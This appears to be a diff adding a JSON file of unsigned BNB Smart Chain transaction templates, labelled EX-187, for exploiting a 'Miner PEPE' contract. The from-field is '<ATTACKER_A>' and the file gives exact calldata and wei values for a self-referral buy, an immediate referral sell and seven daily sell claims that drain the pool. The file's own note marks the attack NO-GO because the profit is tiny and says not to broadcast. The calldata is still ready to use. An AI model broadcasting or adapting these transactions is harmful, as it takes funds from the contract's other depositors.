@@ -1,0 +1,33 @@
+{
+  "chain_id": 56,
+  "network": "BNB Smart Chain",
+  "pinned_block": 141282937,
+  "note": "Unsigned tx templates for EX-187 Miner PEPE. VERDICT NO-GO (net ~$0.40 7d / ~$0.62 30d < $5; 7-day lock). Pool balance 0.001902993553181139 BNB is the hard cap (~$0.87). Do not broadcast; keep as calldata templates.",
+  "transactions": [
+    {
+      "step": "buyPepes_with_self_referral",
+      "from": "<ATTACKER_A>",
+      "to": "0x93Fb89601B5C3253b50c8d650C11bDfe5FB7EE3F",
+      "value_wei": "951496776590569",
+      "value_hex": "0x361619b5fa4e9",
+      "data": "0x74c5c66800000000000000000000000000000000000000000000000000000000000000b2",
+      "note": "buyPepes(ref=R=0x...00B2 placeholder); deposit=floor(pool/2)=0.000951496776590569 BNB; replace ref address"
+    },
+    {
+      "step": "referral_immediate_sell",
+      "from": "<REFERENCE_R>",
+      "to": "0x93Fb89601B5C3253b50c8d650C11bDfe5FB7EE3F",
+      "value_wei": "0",
+      "data": "0x0f2afaae",
+      "note": "sellPepes(); R sells 20% referral credit immediately (~0.000157 BNB net after 3% fee)"
+    },
+    {
+      "step": "daily_claim_x7_registered_A",
+      "from": "<ATTACKER_A>",
+      "to": "0x93Fb89601B5C3253b50c8d650C11bDfe5FB7EE3F",
+      "value_wei": "0",
+      "data": "0x0f2afaae",
+      "note": "sellPepes() after each 86,400s warp/wall-clock day; only one day accrual per claim due min(86400,dt) cap; repeat 7 times for dossier path"
+    }
+  ]
+}
